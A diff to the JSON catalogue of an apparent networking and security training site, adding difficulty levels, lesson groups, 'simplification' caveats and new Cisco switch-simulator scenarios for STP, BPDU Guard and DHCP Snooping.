@@ -6,9 +6,12 @@
   "category": "Networking",
   "track": "Networking",
   "minutes": 15,
+  "level": "Beginner",
   "lesson": "networking",
+  "group": "Ports and rules",
   "skill": "What each of the 7 layers does, and how data is wrapped and unwrapped",
   "intro": "Follow one web request down the stack, across the wire and back up. Then sort real things into the right layer.",
+  "simplification": "Real protocols don't always sit neatly in one layer, and the internet itself runs on the four-layer TCP/IP model (shown alongside). The sort uses the answers exams expect.",
   "mnemonics": [
    {
     "dir": "Layer 7 → 1",
@@ -356,9 +359,12 @@
   "category": "Networking",
   "track": "Networking",
   "minutes": 12,
+  "level": "Beginner",
   "lesson": "networking",
+  "group": "Cables, switches and VLANs",
   "skill": "Star, bus, ring, mesh, spine-and-leaf and more: what fails when a cable or device dies",
   "intro": "Click a cable or a device to break it. Green devices can still reach the target; red ones can't.",
+  "simplification": "Reachability only: each cable or device either works or is broken. Real networks add redundancy protocols, link speeds and partial failures.",
   "topologies": [
    {
     "id": "star",
@@ -1268,9 +1274,12 @@
   "category": "Networking",
   "track": "Networking",
   "minutes": 12,
+  "level": "Beginner",
   "lesson": "networking",
+  "group": "Ports and rules",
   "skill": "The ports every IT and security pro should know: flip the cards, then beat the quick-fire drill",
   "intro": "A port number tells a computer which program a message is for, like a flat number on a block of flats. Flip the cards to learn them, then take the drill.",
+  "simplification": "These are the standard default ports. A service can be moved to any port, so a port number suggests a service but doesn't prove it.",
   "protocols": [
    {
     "id": "ftp",
@@ -1557,9 +1566,11 @@
   "id": "bits-on-the-wire",
   "kind": "bits",
   "lesson": "networking",
+  "group": "Bits and addresses",
   "category": "Networking",
   "track": "Networking",
   "minutes": 8,
+  "level": "Beginner",
   "title": "Bits on the wire: binary, hex and text",
   "card": "Watch a word cross a cable as ones and zeros",
   "skill": "Convert between characters, numbers, binary and hex",
@@ -1625,9 +1636,12 @@
   "category": "Networking",
   "track": "Networking",
   "minutes": 15,
+  "level": "Beginner",
   "lesson": "networking",
+  "group": "Bits and addresses",
   "skill": "See the network/host split in binary, then work out networks, broadcasts and host counts",
   "intro": "A subnet mask splits an IP address into two parts: which network you're on, and which device you are. Drag the prefix and watch the bits move.",
+  "simplification": "IPv4 only. The maths is exact; IPv6 addressing works differently and is in the modern networks lesson.",
   "exploreGoal": 4,
   "practiceLength": 8,
   "passScore": 6,
@@ -1640,7 +1654,9 @@
   "category": "Networking",
   "track": "Networking",
   "minutes": 12,
+  "level": "Intermediate",
   "lesson": "networking",
+  "group": "How a request travels",
   "skill": "Use ping, traceroute and nslookup to find why a site won't load",
   "title": "Network detective: name resolution",
   "host": "helpdesk",
@@ -1671,7 +1687,7 @@
    ],
    "records": {
     "intranet.corp": "192.168.1.20",
-    "www.example.com": "93.184.216.34"
+    "www.example.com": "203.0.113.80"
    },
    "isp": [
     {
@@ -1713,7 +1729,7 @@
      "ms": 14
     },
     {
-     "ip": "93.184.216.34",
+     "ip": "203.0.113.80",
      "name": "example",
      "up": true,
      "ms": 18,
@@ -1806,7 +1822,7 @@
     "hint": "nslookup www.example.com, then nslookup www.example.com 8.8.8.8",
     "nudge": "A DNS lookup tool can ask a particular server. Ask the PC's own server first, then name a different one and compare.",
     "why": "DNS turns names into addresses. If one server fails where another answers for the same name, the fault is that server, not the name or the internet.",
-    "found": "Your DNS server timed out; 8.8.8.8 answered 93.184.216.34 for the same name. The name exists and the internet works, so the fault is dns01 (192.168.1.10).",
+    "found": "Your DNS server timed out; 8.8.8.8 answered 203.0.113.80 for the same name. The name exists and the internet works, so the fault is dns01 (192.168.1.10).",
     "walk": [
      [
       "pc01",
@@ -1939,6 +1955,7 @@
   "category": "Networking",
   "track": "Networking",
   "minutes": 15,
+  "level": "Intermediate",
   "lesson": "network-ops",
   "title": "Why is the network slow?",
   "skill": "Troubleshoot a slow network step by step: latency, jitter, packet loss and congestion",
@@ -2192,6 +2209,7 @@
   "category": "Networking",
   "track": "Networking",
   "minutes": 10,
+  "level": "Intermediate",
   "lesson": "network-modern",
   "title": "IPv6: read a PC's addresses",
   "skill": "Read IPv6 addresses: global, temporary and link-local, shortening, and dual stack",
@@ -2369,10 +2387,12 @@
   "category": "Networking",
   "track": "Networking",
   "minutes": 8,
-  "lesson": "networking",
+  "level": "Beginner",
+  "lesson": "ddos",
   "skill": "See the TCP three-way handshake, watch a SYN flood exhaust a server, and stop it with SYN cookies",
   "title": "TCP handshake & SYN flood",
   "intro": "Every TCP connection opens with a three-way handshake. Watch one happen, then launch a SYN flood and see how it stops real users getting in, and how one setting defends against it.",
+  "simplification": "The server has 8 half-open slots held for 8 ticks, so a flood fills it in seconds. Real servers hold hundreds or thousands and wait about a minute, but a flood works the same way.",
   "slots": 8,
   "holdTicks": 8,
   "card": "The handshake, a SYN flood, and the fix"
@@ -2383,13 +2403,16 @@
   "category": "Networking",
   "track": "Foundations",
   "minutes": 20,
+  "level": "Beginner",
   "lesson": "networking",
+  "group": "How a request travels",
+  "hideFromLessonPractice": true,
   "series": "How an app talks to the internet",
   "part": 1,
   "next": "one-request",
   "title": "How a request finds its server",
   "skill": "Follow one app's request from a name to a server: DNS and TTLs, ports and localhost, MAC addresses and ARP, routing and traceroute, NAT, and network tiers",
-  "intro": "Before the Hopper app (made up) can ask anything, it has to find the server. Six stops, one idea each.",
+  "intro": "The office network you built uses the same ideas as the networks behind apps. Now follow a phone request as it finds Hopper’s server, a fictional ride-booking service.",
   "simplification": "Simplified for learning: the DNS chain is shown as root, TLD and the domain's own server, with no other caches in between; .example names are reserved, so these servers are illustrative. MAC addresses use the range set aside for documentation (00:00:5e:00:53:xx). Traceroute timings are made up but in a realistic range. The NAT table works like a home router's; real ones also time entries out. Security groups are modelled on cloud ones (allow rules only, sources as other groups).",
   "chapters": [
    {
@@ -2411,51 +2434,6 @@
     "deeper": {
      "href": "#mission-dns",
      "label": "Mission: Why won't the intranet load? (a stale DNS record)"
-    }
-   },
-   {
-    "id": "ports",
-    "label": "Ports",
-    "title": "Many services, one machine",
-    "host": "203.0.113.10",
-    "services": [
-     {
-      "name": "Website (nginx)",
-      "process": "nginx",
-      "port": 443,
-      "bind": "0.0.0.0",
-      "pid": 812,
-      "fd": 6,
-      "backlog": 511,
-      "public": true
-     },
-     {
-      "name": "Database (PostgreSQL)",
-      "process": "postgres",
-      "port": 5432,
-      "bind": "127.0.0.1",
-      "pid": 901,
-      "fd": 7,
-      "backlog": 244,
-      "public": false
-     },
-     {
-      "name": "Cache (Redis)",
-      "process": "redis-server",
-      "port": 6379,
-      "bind": "0.0.0.0",
-      "pid": 877,
-      "fd": 6,
-      "backlog": 511,
-      "public": false
-     }
-    ],
-    "idea": "One server, several services, each on its own port. 0.0.0.0 means anyone can connect; 127.0.0.1 (localhost) means only the server itself. Up isn't the same as reachable.",
-    "goal": "Lock it down: other machines reach only the website, while the database and cache still answer on the server itself.",
-    "security": "Databases and caches open to everyone get found fast. Exposed Redis is often hijacked within minutes. Listen on localhost unless something else must connect.",
-    "deeper": {
-     "href": "#lab-ports-protocols",
-     "label": "Lab: Ports and protocols"
     }
    },
    {
@@ -2603,6 +2581,51 @@
     }
    },
    {
+    "id": "ports",
+    "label": "Ports",
+    "title": "Many services, one machine",
+    "host": "203.0.113.10",
+    "services": [
+     {
+      "name": "Website (nginx)",
+      "process": "nginx",
+      "port": 443,
+      "bind": "0.0.0.0",
+      "pid": 812,
+      "fd": 6,
+      "backlog": 511,
+      "public": true
+     },
+     {
+      "name": "Database (PostgreSQL)",
+      "process": "postgres",
+      "port": 5432,
+      "bind": "127.0.0.1",
+      "pid": 901,
+      "fd": 7,
+      "backlog": 244,
+      "public": false
+     },
+     {
+      "name": "Cache (Redis)",
+      "process": "redis-server",
+      "port": 6379,
+      "bind": "0.0.0.0",
+      "pid": 877,
+      "fd": 6,
+      "backlog": 511,
+      "public": false
+     }
+    ],
+    "idea": "One server, several services, each on its own port. 0.0.0.0 means anyone can connect; 127.0.0.1 (localhost) means only the server itself. Up isn't the same as reachable.",
+    "goal": "Lock it down: other machines reach only the website, while the database and cache still answer on the server itself.",
+    "security": "Databases and caches open to everyone get found fast. Exposed Redis is often hijacked within minutes. Listen on localhost unless something else must connect.",
+    "deeper": {
+     "href": "#lab-ports-protocols",
+     "label": "Lab: Ports and protocols"
+    }
+   },
+   {
     "id": "tiers",
     "label": "Tiers",
     "title": "Control the traffic between layers",
@@ -2697,7 +2720,10 @@
   "category": "Networking",
   "track": "Foundations",
   "minutes": 25,
+  "level": "Beginner",
   "lesson": "networking",
+  "group": "How a request travels",
+  "hideFromLessonPractice": true,
   "title": "One request, start to finish",
   "skill": "Follow one app's request through HTTP, TCP and UDP, TLS, a load balancer, a reverse proxy, a firewall and WebSockets",
   "intro": "Hopper (a made-up ride app) asks where your driver is. Seven ideas carry that request there and back.",
@@ -3079,19 +3105,23 @@
   "category": "Network security",
   "track": "Networking",
   "minutes": 6,
+  "level": "Beginner",
   "lesson": "encryption",
   "skill": "See why Telnet is unsafe and SSH is secure by watching what an eavesdropper captures",
   "title": "Telnet vs SSH: what a sniffer sees",
   "intro": "Old protocols like Telnet send your password across the network in plain text. Send a login over Telnet and then SSH, and watch exactly what someone listening on the wire captures.",
+  "simplification": "A drawn capture, not a real one. Telnet really does send every keystroke in plain text; the SSH bytes shown are made-up random-looking data, as encrypted traffic looks.",
   "card": "Sniff a login and see what encryption hides"
  },
  {
   "id": "man-in-the-middle",
   "kind": "mitm",
   "lesson": "networking",
+  "group": "Cables, switches and VLANs",
   "category": "Network security",
   "track": "Networking",
   "minutes": 10,
+  "level": "Beginner",
   "title": "Man in the middle: ARP spoofing, watched",
   "card": "Watch forged ARP replies bend traffic through a laptop",
   "skill": "Spot ARP spoofing in arp -a and stop it with Dynamic ARP Inspection",
@@ -3156,10 +3186,13 @@
   "category": "Networking",
   "track": "Networking",
   "minutes": 8,
+  "level": "Beginner",
   "lesson": "networking",
+  "group": "Cables, switches and VLANs",
   "skill": "Wire an RJ45 connector to T568A/T568B and tell a straight-through cable from a crossover",
   "title": "Build an Ethernet cable",
   "intro": "Ever wondered what's inside the clear plug on a network cable? Eight tiny wires in a set order. Arrange them correctly, learn the two standards, and see what makes a cable straight-through or crossover.",
+  "simplification": "Pin order only. A real cable also needs the right category, a good crimp and a tester, and most modern ports sort out crossover themselves (Auto-MDIX).",
   "card": "Wire an RJ45 plug, T568A or B"
  },
  {
@@ -3167,6 +3200,7 @@
   "category": "Network security",
   "track": "Networking",
   "minutes": 12,
+  "level": "Beginner",
   "lesson": "wireless",
   "title": "Wi-Fi survey: what's in the air?",
   "skill": "Read a Wi-Fi scan: bands, channels, security, and a network that shouldn't be there",
@@ -3341,7 +3375,9 @@
   "category": "Network security",
   "track": "Networking",
   "minutes": 25,
+  "level": "Intermediate",
   "lesson": "networking",
+  "group": "Cables, switches and VLANs",
   "glance": "Each switch port belongs to one VLAN, like a room: a device only reaches others in its own room. A trunk is the corridor that carries every room to the next switch.",
   "title": "VLANs: one network, kept apart",
   "skill": "Create VLANs, assign access and voice ports, and trunk them between Cisco switches",
@@ -4190,7 +4226,9 @@
   "category": "Network security",
   "track": "Networking",
   "minutes": 25,
+  "level": "Intermediate",
   "lesson": "networking",
+  "group": "Cables, switches and VLANs",
   "glance": "VLANs can't reach each other on their own. A router joins them: each VLAN gets its own gateway on one router port (router on a stick), and an access list decides who may cross.",
   "title": "Inter-VLAN routing: letting VLANs talk",
   "skill": "Route between VLANs with a router on a stick (802.1Q subinterfaces), then filter it with an extended ACL",
@@ -4810,11 +4848,13 @@
   "category": "Networking",
   "track": "Networking",
   "minutes": 20,
+  "level": "Beginner",
   "lesson": "networking",
+  "group": "Cables, switches and VLANs",
   "title": "Network builder: see who can talk to whom",
   "skill": "Build networks with switches, VLANs, trunks and a router, and see every broadcast domain light up as you change it",
   "intro": "Add PCs, switches and routers, cable them up, and set IPs and VLANs. Every broadcast domain gets its own colour, live.",
-  "simplification": "Simplified for learning: switches model Cisco Catalyst 2960 VLANs, trunks and DTP; routers only know the networks they have an address on (no static or dynamic routing); PCs are Windows with one network card, and a fixed address unless set to DHCP. A router can hand out addresses from an IOS DHCP pool to PCs in the same broadcast domain; there's no DHCP relay (ip helper-address) and leases don't expire, and a PC no server answers gives itself a 169.254 address at once rather than after a minute. Spanning tree, MAC address tables and ARP caches aren't modelled. Switch commands follow IOS 15 and ping output follows Windows. Your network is saved in this browser only.",
+  "simplification": "A bounded teaching model, not a packet-level simulator. Switches model Cisco Catalyst 2960-style VLANs, trunks and DTP. The builder calculates simplified per-VLAN spanning-tree roles and demonstrates BPDU Guard and DHCP Snooping with teaching rules; it does not exchange real BPDUs or DHCP packets, run STP timers, model path costs or implement every Cisco feature. After a successful same-VLAN PC exchange, it records dynamic MAC-table entries and can show a compact unknown-unicast flood/known-unicast trace; it does not animate individual Ethernet frames, model MAC ageing or simulate packet loss. PC ARP caches record the local or next-hop IP-to-MAC mapping after a successful exchange, but ARP request/reply frames are not animated. Routers know only directly connected networks (no static or dynamic routing). PCs are Windows-style devices with one network card and a fixed address unless DHCP is enabled. A router can hand out addresses from an IOS-style DHCP pool to PCs in the same broadcast domain; there is no DHCP relay (ip helper-address), leases do not expire, and a PC with no DHCP answer uses a 169.254 address immediately rather than waiting. Switch commands follow IOS 15 and ping output follows Windows. Your network is saved in this browser only.",
   "goals": [
    {
     "id": "ping",
@@ -5323,6 +5363,280 @@
     }
    },
    {
+    "id": "redundant",
+    "label": "Redundant switches (STP loop protection)",
+    "about": "Three switches form a triangle. The physical third link is kept, but STP blocks one port on it so frames cannot loop. Select S3 and inspect show spanning-tree, then shut S1 Gi0/2 and watch S3 Gi0/2 become the root port.",
+    "network": {
+     "devices": {
+      "S1": {
+       "kind": "switch",
+       "ports": {
+        "Gi0/1": {
+         "mode": "trunk"
+        },
+        "Gi0/2": {
+         "mode": "trunk"
+        }
+       }
+      },
+      "S2": {
+       "kind": "switch",
+       "ports": {
+        "Gi0/1": {
+         "mode": "trunk"
+        },
+        "Gi0/2": {
+         "mode": "trunk"
+        }
+       }
+      },
+      "S3": {
+       "kind": "switch",
+       "ports": {
+        "Gi0/1": {
+         "mode": "trunk"
+        },
+        "Gi0/2": {
+         "mode": "trunk"
+        }
+       }
+      },
+      "PC1": {
+       "kind": "pc",
+       "ip": "192.168.1.10",
+       "mask": "255.255.255.0"
+      },
+      "PC2": {
+       "kind": "pc",
+       "ip": "192.168.1.20",
+       "mask": "255.255.255.0"
+      }
+     },
+     "links": [
+      {
+       "a": [
+        "S1",
+        "Gi0/1"
+       ],
+       "b": [
+        "S2",
+        "Gi0/1"
+       ]
+      },
+      {
+       "a": [
+        "S1",
+        "Gi0/2"
+       ],
+       "b": [
+        "S3",
+        "Gi0/1"
+       ]
+      },
+      {
+       "a": [
+        "S2",
+        "Gi0/2"
+       ],
+       "b": [
+        "S3",
+        "Gi0/2"
+       ]
+      },
+      {
+       "a": [
+        "PC1",
+        "NIC"
+       ],
+       "b": [
+        "S2",
+        "Fa0/1"
+       ]
+      },
+      {
+       "a": [
+        "PC2",
+        "NIC"
+       ],
+       "b": [
+        "S3",
+        "Fa0/1"
+       ]
+      }
+     ],
+     "layout": {
+      "S1": [
+       450,
+       95
+      ],
+      "S2": [
+       230,
+       285
+      ],
+      "S3": [
+       670,
+       285
+      ],
+      "PC1": [
+       230,
+       490
+      ],
+      "PC2": [
+       670,
+       490
+      ]
+     }
+    }
+   },
+   {
+    "id": "bpdu-guard",
+    "label": "BPDU Guard protects an edge port",
+    "about": "S1 Fa0/2 is configured as an edge port with BPDU Guard, but someone has connected S3 to it. Inspect show interfaces status on S1: the port is err-disabled. The separate S1-S3 uplink keeps the network connected. Disable BPDU Guard on Fa0/2 to see the protected link return, then re-enable it.",
+    "network": {
+     "devices": {
+      "S1": {
+       "kind": "switch",
+       "ports": {
+        "Gi0/1": {
+         "mode": "trunk"
+        },
+        "Gi0/2": {
+         "mode": "trunk"
+        },
+        "Fa0/2": {
+         "mode": "access",
+         "access": 1,
+         "portfast": true,
+         "bpduGuard": true
+        }
+       }
+      },
+      "S2": {
+       "kind": "switch",
+       "ports": {
+        "Gi0/1": {
+         "mode": "trunk"
+        }
+       }
+      },
+      "S3": {
+       "kind": "switch",
+       "ports": {
+        "Gi0/1": {
+         "mode": "trunk"
+        },
+        "Gi0/2": {
+         "mode": "trunk"
+        }
+       }
+      },
+      "PC1": {
+       "kind": "pc",
+       "ip": "192.168.1.10",
+       "mask": "255.255.255.0"
+      },
+      "PC2": {
+       "kind": "pc",
+       "ip": "192.168.1.20",
+       "mask": "255.255.255.0"
+      },
+      "PC3": {
+       "kind": "pc",
+       "ip": "192.168.1.30",
+       "mask": "255.255.255.0"
+      }
+     },
+     "links": [
+      {
+       "a": [
+        "S1",
+        "Gi0/1"
+       ],
+       "b": [
+        "S2",
+        "Gi0/1"
+       ]
+      },
+      {
+       "a": [
+        "S1",
+        "Gi0/2"
+       ],
+       "b": [
+        "S3",
+        "Gi0/1"
+       ]
+      },
+      {
+       "a": [
+        "S1",
+        "Fa0/2"
+       ],
+       "b": [
+        "S3",
+        "Gi0/2"
+       ]
+      },
+      {
+       "a": [
+        "PC1",
+        "NIC"
+       ],
+       "b": [
+        "S1",
+        "Fa0/1"
+       ]
+      },
+      {
+       "a": [
+        "PC2",
+        "NIC"
+       ],
+       "b": [
+        "S2",
+        "Fa0/1"
+       ]
+      },
+      {
+       "a": [
+        "PC3",
+        "NIC"
+       ],
+       "b": [
+        "S3",
+        "Fa0/1"
+       ]
+      }
+     ],
+     "layout": {
+      "S1": [
+       450,
+       95
+      ],
+      "S2": [
+       220,
+       285
+      ],
+      "S3": [
+       680,
+       285
+      ],
+      "PC1": [
+       450,
+       300
+      ],
+      "PC2": [
+       220,
+       490
+      ],
+      "PC3": [
+       680,
+       490
+      ]
+     }
+    }
+   },
+   {
     "id": "blank",
     "label": "Empty canvas",
     "about": "Start from nothing: add devices with the buttons above.",
@@ -5330,6 +5644,127 @@
      "devices": {},
      "links": [],
      "layout": {}
+    }
+   },
+   {
+    "id": "dhcp-snooping",
+    "label": "DHCP Snooping: trust the server-facing port",
+    "about": "S1 protects VLAN 1 with DHCP Snooping. The router-facing Gi0/1 is deliberately untrusted, so DHCP offers are blocked and the PCs fall back to link-local addresses. Inspect show ip dhcp snooping, then configure interface Gi0/1 with ip dhcp snooping trust. Renew PC1 with ipconfig /renew. The router-facing port is trusted; the client-facing ports stay untrusted.",
+    "network": {
+     "devices": {
+      "S1": {
+       "kind": "switch",
+       "dhcpSnooping": {
+        "enabled": true,
+        "vlans": [
+         1
+        ]
+       },
+       "ports": {
+        "Gi0/1": {
+         "mode": "access",
+         "access": 1
+        },
+        "Fa0/1": {
+         "mode": "access",
+         "access": 1
+        },
+        "Fa0/2": {
+         "mode": "access",
+         "access": 1
+        }
+       }
+      },
+      "R1": {
+       "kind": "router",
+       "ports": {
+        "G0/0": {
+         "subs": [
+          {
+           "tag": null,
+           "ip": "192.168.1.1",
+           "mask": "255.255.255.0"
+          }
+         ]
+        }
+       },
+       "dhcp": {
+        "pools": {
+         "LAN": {
+          "network": "192.168.1.0",
+          "mask": "255.255.255.0",
+          "gw": "192.168.1.1",
+          "dns": "1.1.1.1"
+         }
+        },
+        "excluded": [
+         [
+          "192.168.1.1",
+          "192.168.1.20"
+         ]
+        ],
+        "bindings": {}
+       }
+      },
+      "PC1": {
+       "kind": "pc",
+       "dhcp": true
+      },
+      "PC2": {
+       "kind": "pc",
+       "dhcp": true
+      }
+     },
+     "links": [
+      {
+       "a": [
+        "R1",
+        "G0/0"
+       ],
+       "b": [
+        "S1",
+        "Gi0/1"
+       ]
+      },
+      {
+       "a": [
+        "PC1",
+        "NIC"
+       ],
+       "b": [
+        "S1",
+        "Fa0/1"
+       ]
+      },
+      {
+       "a": [
+        "PC2",
+        "NIC"
+       ],
+       "b": [
+        "S1",
+        "Fa0/2"
+       ]
+      }
+     ],
+     "layout": {
+      "R1": [
+       450,
+       95
+      ],
+      "S1": [
+       450,
+       285
+      ],
+      "PC1": [
+       230,
+       485
+      ],
+      "PC2": [
+       670,
+       485
+      ]
+     }
     }
    }
   ],
@@ -5349,6 +5784,7 @@
   "category": "Linux",
   "track": "Linux",
   "minutes": 15,
+  "level": "Beginner",
   "lesson": "linux",
   "skill": "Navigate, read, search and fix files from the command line",
   "intro": "A simulated Linux server with a small set of real commands. Type help to see them.",
@@ -5592,7 +6028,10 @@
      "piped": [
       "grep",
       "wc"
-     ]
+     ],
+     "pipedCount": 4,
+     "pipedFile": "/var/log/auth.log",
+     "pipedPattern": "Failed"
     }
    },
    {
@@ -5724,6 +6163,7 @@
   "category": "Linux",
   "track": "Linux",
   "minutes": 15,
+  "level": "Beginner",
   "lesson": "linux",
   "title": "Who can read this file? Linux permissions",
   "skill": "Read ls -l, fix over-shared files with chmod and chown, and predict exactly who can read, change or run a file",
@@ -6106,6 +6546,7 @@
   "category": "Linux",
   "track": "Linux",
   "minutes": 12,
+  "level": "Intermediate",
   "title": "Three ways to root: a privilege escalation audit",
   "card": "Close the three ways a user could become root",
   "skill": "Find and fix SUID, cron and sudo misconfigurations on Linux",
@@ -6222,6 +6663,7 @@
   "category": "Cryptography",
   "track": "Foundations",
   "minutes": 20,
+  "level": "Beginner",
   "lesson": "encryption",
   "title": "Hashing: fingerprints, MD5, SHA-1 and passwords",
   "skill": "Use hashes to check files, explain why MD5 and SHA-1 are retired, and see why passwords need salts and slow hashes",
@@ -6441,6 +6883,7 @@
   "title": "Log detective",
   "track": "SOC",
   "minutes": 8,
+  "level": "Beginner",
   "skill": "Reading Linux authentication logs, the bread and butter of SOC work",
   "intro": "It's 9am. Overnight, web-01 logged a burst of failed SSH logins. Search the log and work out what happened.",
   "lesson": "soc",
@@ -6527,6 +6970,7 @@
   "title": "Header inspector",
   "track": "Phishing",
   "minutes": 6,
+  "level": "Beginner",
   "skill": "Reading raw email headers to spot spoofing",
   "intro": "Jordan forwarded a 'bank security alert' and asked if it's real. The email looks perfect, but the headers tell the true story. Open Original to read them.",
   "lesson": "phishing",
@@ -6657,8 +7101,10 @@
   "title": "Score it: CVSS builder",
   "track": "Vulnerability management",
   "minutes": 10,
+  "level": "Beginner",
   "skill": "Turning a bug description into a CVSS 3.1 severity score",
   "intro": "Security teams describe every vulnerability with the same eight CVSS metrics. Read each scenario, pick the metrics, and watch the score update live. Match the official vector to pass.",
+  "simplification": "Scored with the CVSS 3.1 base formula only. Real assessments also weigh temporal and environmental metrics, and analysts can disagree on a metric.",
   "lesson": "vuln-management",
   "kind": "cvss",
   "scenarios": [
@@ -6691,6 +7137,7 @@
   "category": "Ethical hacking",
   "track": "Ethical hacking",
   "minutes": 12,
+  "level": "Beginner",
   "lesson": "osint",
   "skill": "Stay inside an authorised scope while finding live hosts and open ports",
   "title": "Authorised recon: staying in scope",
@@ -6876,6 +7323,7 @@
   "category": "Ethical hacking",
   "track": "Ethical hacking",
   "minutes": 10,
+  "level": "Beginner",
   "lesson": "osint",
   "title": "Scope it: the rules of engagement",
   "skill": "Read a penetration test's rules of engagement and stay inside them",
@@ -7018,6 +7466,7 @@
   "category": "Ethical hacking",
   "track": "Ethical hacking",
   "minutes": 12,
+  "level": "Intermediate",
   "lesson": "osint",
   "title": "Read the scan: nmap results",
   "skill": "Read nmap service-scan output and decide what matters",
@@ -7180,6 +7629,7 @@
   "category": "Ethical hacking",
   "track": "Ethical hacking",
   "minutes": 10,
+  "level": "Intermediate",
   "lesson": "vuln-management",
   "title": "Is it real? Validating scanner findings",
   "skill": "Separate real findings from false positives, then decide what to fix first",
@@ -7312,6 +7762,7 @@
   "category": "Ethical hacking",
   "track": "Ethical hacking",
   "minutes": 10,
+  "level": "Intermediate",
   "lesson": "osint",
   "title": "Fix the recon script",
   "skill": "Read a Bash recon script and change it to fit this test's scope",
@@ -7431,6 +7882,7 @@
   "category": "Ethical hacking",
   "track": "Ethical hacking",
   "minutes": 10,
+  "level": "Intermediate",
   "lesson": "identity",
   "title": "Read the automation script",
   "skill": "Read a Python script that automates a test, and check it against the rules",
@@ -7556,6 +8008,7 @@
   "category": "Ethical hacking",
   "track": "Ethical hacking",
   "minutes": 10,
+  "level": "Beginner",
   "lesson": "security-controls",
   "title": "Walk-in: a physical test's notes",
   "skill": "Name physical attack techniques and the controls that stop them",
@@ -7685,6 +8138,7 @@
   "category": "Ethical hacking",
   "track": "Ethical hacking",
   "minutes": 12,
+  "level": "Intermediate",
   "title": "Write the finding: from evidence to a report and debrief",
   "card": "Turn test evidence into a finding the client acts on",
   "skill": "Write a pen test finding (title, CVSS, impact, steps, fix) and debrief the client",
@@ -7759,6 +8213,7 @@
   "category": "Ethical hacking",
   "track": "Ethical hacking",
   "minutes": 8,
+  "level": "Intermediate",
   "lesson": "vuln-management",
   "title": "Leave it as you found it: clean-up",
   "skill": "Track what a test changed and restore every system before sign-off",
@@ -7857,6 +8312,7 @@
   "category": "Web & cloud",
   "track": "Web security",
   "minutes": 10,
+  "level": "Beginner",
   "lesson": "web-sqli",
   "title": "Read the log: SQL injection",
   "skill": "Spot SQL injection in a web server log, judge whether it worked and say what fixes it",
@@ -8029,6 +8485,7 @@
   "category": "Web & cloud",
   "track": "Web security",
   "minutes": 15,
+  "level": "Intermediate",
   "lesson": "web-sqli",
   "safety": "webattack",
   "title": "Break into the shop: SQL injection",
@@ -8177,6 +8634,7 @@
   "category": "Web & cloud",
   "track": "Web security",
   "minutes": 10,
+  "level": "Beginner",
   "lesson": "web-xss",
   "title": "The review that ran a script",
   "skill": "Recognise stored XSS, follow it to a stolen session and choose the fixes",
@@ -8316,6 +8774,7 @@
   "category": "Web & cloud",
   "track": "Web security",
   "minutes": 12,
+  "level": "Intermediate",
   "title": "Talk to the API: JSON and two classic flaws",
   "card": "Send requests, read JSON, find what the API forgot to check",
   "skill": "Read API requests and JSON, and spot broken object and property level authorisation",
@@ -8437,6 +8896,7 @@
   "category": "Web & cloud",
   "track": "Web security",
   "minutes": 8,
+  "level": "Beginner",
   "lesson": "web-access",
   "title": "One number at a time: an IDOR",
   "skill": "Spot broken access control in an application log and say what the fix is",
@@ -8566,6 +9026,7 @@
   "category": "SOC & incident response",
   "track": "SOC",
   "minutes": 10,
+  "level": "Intermediate",
   "lesson": "ransomware",
   "title": "Before the ransom note",
   "skill": "Read a ransomware timeline: spot the early warnings, the data theft and the backup sabotage, and choose the first response",
@@ -8696,6 +9157,7 @@
   "category": "SOC & incident response",
   "track": "SOC",
   "minutes": 10,
+  "level": "Intermediate",
   "title": "Peel the payload: decode an obfuscated command",
   "card": "Unwrap a hidden PowerShell command layer by layer",
   "skill": "Decode Base64, UTF-16LE and reversed strings to find a payload's indicators",
@@ -8750,6 +9212,7 @@
   "category": "SOC & incident response",
   "track": "SOC",
   "minutes": 10,
+  "level": "Intermediate",
   "lesson": "malware",
   "title": "What ran on the laptop?",
   "skill": "Read a process tree: find how malware got in, what it stole and how it stays, then choose the response",
@@ -8900,6 +9363,7 @@
   "category": "Network security",
   "track": "Networking",
   "minutes": 8,
+  "level": "Beginner",
   "title": "Hold the door: a SYN flood",
   "card": "Watch spoofed SYNs fill a server's queue",
   "skill": "Explain how a SYN flood works and what each defence buys",
@@ -8974,6 +9438,7 @@
   "category": "SOC & incident response",
   "track": "SOC",
   "minutes": 8,
+  "level": "Beginner",
   "lesson": "ddos",
   "title": "Attack, or just busy?",
   "skill": "Tell a flash crowd from a DDoS, recognise a reflection attack and know who can stop it",
@@ -9132,6 +9597,7 @@
   "category": "Web & cloud",
   "track": "Cloud",
   "minutes": 10,
+  "level": "Intermediate",
   "lesson": "cloud",
   "title": "The bucket left open",
   "skill": "Read an S3 bucket policy and CloudTrail events: find who opened it, who got in and how to share safely",
@@ -9260,6 +9726,7 @@
   "category": "Cryptography",
   "track": "Foundations",
   "minutes": 8,
+  "level": "Beginner",
   "lesson": "certificates",
   "title": "Why the padlock broke",
   "skill": "Read a certificate's names, dates and issuer, and match each browser warning to its cause and fix",
@@ -9394,7 +9861,8 @@
   "category": "Identity",
   "track": "Foundations",
   "minutes": 8,
-  "safety": "sim",
+  "level": "Beginner",
+  "safety": "account",
   "title": "Guard your account",
   "card": "Passphrases, one password per site, and the 2am prompt",
   "skill": "Choose a strong passphrase, avoid password reuse, and refuse an MFA prompt you didn't start",
@@ -9466,6 +9934,7 @@
   "category": "Identity & email",
   "track": "SOC",
   "minutes": 8,
+  "level": "Beginner",
   "lesson": "identity",
   "title": "One password, every account",
   "skill": "Spot a password spray in a sign-in log, find the account that fell and close the gap MFA didn't cover",
@@ -9600,6 +10069,7 @@
   "category": "Web & cloud",
   "track": "Vulnerability management",
   "minutes": 8,
+  "level": "Intermediate",
   "lesson": "supply-chain",
   "title": "One extra letter",
   "skill": "Spot a typosquatted dependency, understand install scripts and respond to stolen build secrets",
@@ -9728,6 +10198,7 @@
   "category": "Governance",
   "track": "Foundations",
   "minutes": 7,
+  "level": "Beginner",
   "lesson": "cia-triad",
   "title": "Which one was hit?",
   "skill": "Sort real-world incidents by what they damaged: confidentiality, integrity or availability",
@@ -9859,162 +10330,208 @@
  },
  {
   "id": "name-the-control",
-  "kind": "doc",
+  "kind": "sort",
   "category": "Governance",
   "track": "Foundations",
   "minutes": 8,
+  "level": "Beginner",
   "lesson": "security-controls",
   "title": "Name that control",
-  "skill": "Classify real security measures by category and type, and spot a compensating control",
+  "skill": "Classify real security measures by what they do: prevent, detect, correct, deter, direct or compensate",
   "card": "Badges, cameras, policies and backups",
-  "intro": "Hartley Logistics has listed its security measures for an audit. Sort each one by what kind of control it is and what it does.",
-  "artifact": {
-   "kind": "doc",
-   "name": "Security measures register",
